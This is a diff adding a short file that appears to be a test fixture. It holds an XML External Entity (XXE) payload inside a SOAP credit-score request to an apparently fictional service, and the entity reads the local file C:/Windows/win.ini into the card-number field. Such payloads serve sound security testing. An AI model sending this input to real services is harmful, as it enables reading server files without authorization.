@@ -1,0 +1,4 @@
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///C:/Windows/win.ini">]>
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:cb="http://loanpath.example/creditbureau">
+  <soap:Body><cb:GetCreditScoreRequest><cb:pan>&xxe;</cb:pan></cb:GetCreditScoreRequest></soap:Body>
+</soap:Envelope>
